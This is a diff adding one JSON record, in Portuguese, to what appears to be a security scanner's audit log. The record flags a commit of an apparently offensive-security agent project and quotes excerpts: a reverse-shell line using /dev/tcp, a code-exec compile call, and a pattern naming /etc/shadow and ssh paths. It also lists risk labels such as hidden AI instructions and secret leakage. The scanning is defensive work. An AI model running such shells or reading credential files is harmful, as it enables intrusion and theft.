@@ -777,5 +777,254 @@
     ]
    }
   }
+ },
+ {
+  "commit": "1f40134396f3908879995695536d45ea602376bb",
+  "data": "2026-12-31",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 5,
+  "trechos": [
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "agent/pivot_tools.go",
+    189,
+    "exec 3<>\"/dev/tcp/$1/$2\" || exit 1"
+   ],
+   [
+    "Monta e prepara código recebido para executar",
+    "agent/py_exec.py",
+    59,
+    "return compile(source, filename, \"exec\")"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "binaryintel/strings.go",
+    64,
+    "{\"file_path\", \"/etc/passwd|/etc/shadow|/etc/sudoers|/etc/ssh/|/etc/ssl/private|/tmp/|/var/tmp/|/dev/shm/|/proc/self/|\" +"
+   ],
+   [
+    "Envio de dado para fora",
+    "skills/nuclei-scan/SKILL.md",
+    46,
+    "4. **OOB / interactsh is OFF by default — <U+0060>-ni<U+0060>.** The default <U+0060>interact.sh<U+0060> is a third party"
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "agent/pivot_tools.go"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "skills/nuclei-scan/SKILL.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "binaryintel/strings.go"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "binaryintel/strings.go"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "agent/tools.go"
+   ],
+   [
+    "alto",
+    "Monta e prepara código recebido para executar",
+    "agent/py_exec.py"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "agent/untrusted_prompt.go"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    ".github/workflows/ci.yml"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: comentário)",
+    "intercept/alwaysallow_denylist.go"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: frase de proibição ou bloqueio)",
+    "db/db.go"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (só citado: comentário)",
+    "db/db.go"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "binaryintel/strings.go"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "evidence/poc_bundle.go"
+   ],
+   [
+    "medio",
+    "Copia todas as variáveis de ambiente (leva todas as chaves) (só citado: teste, exemplo ou documentação)",
+    "skills/api-recon/scripts/test_spider_mpa.py"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "evidence/poc_bundle.go"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "agent/py_exec.py"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: comentário)",
+    "evidence/poc_bundle.go"
+   ],
+   [
+    "medio",
+    "Envio de dado para fora (só citado: endereço de exemplo)",
+    "notify/slack.go"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "agent/py_exec.py"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "agent/goal_gate.go"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "install.sh"
+   ],
+   [
+    "medio",
+    "Instrução escondida em comentário",
+    ".github/pull_request_template.md"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: comentário)",
+    "hardening/apply-intercept-rules.sh"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: frase de proibição ou bloqueio)",
+    "chatbridge/url_credential.go"
+   ],
+   [
+    "medio",
+    "Manda vazar ou revelar segredo (só citado: instrução comum sobre chave, sem destino suspeito)",
+    "agent/untrusted_prompt.go"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: comentário)",
+    "chatbridge/telegram.go"
+   ],
+   [
+    "medio",
+    "Ordem escondida para a inteligência artificial (só citado: frase de ataque citada como exemplo)",
+    "intercept/prompt.go"
+   ],
+   [
+    "medio",
+    "Pede poder de administrador",
+    ".github/workflows/ci.yml"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "binaryintel/strings.go"
+   ],
+   [
+    "medio",
+    "Script que roda sozinho na instalação",
+    "web/package.json"
+   ],
+   [
+    "medio",
+    "Troca a fonte de onde os pacotes são baixados (só citado: instalação de fonte conhecida ou escolhida por variável)",
+    "Dockerfile.jepa"
+   ]
+  ],
+  "cobertura": [
+   1483,
+   3283
+  ],
+  "fora": {
+   "testes": [
+    1694,
+    [
+     "deploy/helm/test/e2e-k3d.sh",
+     "deploy/helm/test/check.sh",
+     "codegraph/race_off_test.go"
+    ]
+   ],
+   "traduções": [
+    12,
+    [
+     "web/src/i18n/index.ts",
+     "web/src/i18n/README.md",
+     "web/src/i18n/README.de.md"
+    ]
+   ],
+   "documentação": [
+    60,
+    [
+     "docs/examples/assessment-run.json",
+     "docs/examples/artex.service",
+     "docs/operator-advisory-review.md"
+    ]
+   ],
+   "dados e arquivos gerados": [
+    9,
+    [
+     "requirements-bbot-meteorjson.lock",
+     "docker/playwright/package-lock.json",
+     "skills/api-recon/scripts/package-lock.json"
+    ]
+   ],
+   "imagens, vídeos e fontes": [
+    19,
+    [
+     "web/public/x-badge-big.svg",
+     "web/public/x-badge.svg",
+     "web/src/app/favicon.ico"
+    ]
+   ],
+   "passou do limite de leitura": [
+    6,
+    [
+     "README.md",
+     "README.de.md",
+     "db/schema.sql"
+    ]
+   ]
+  }
  }
 ]
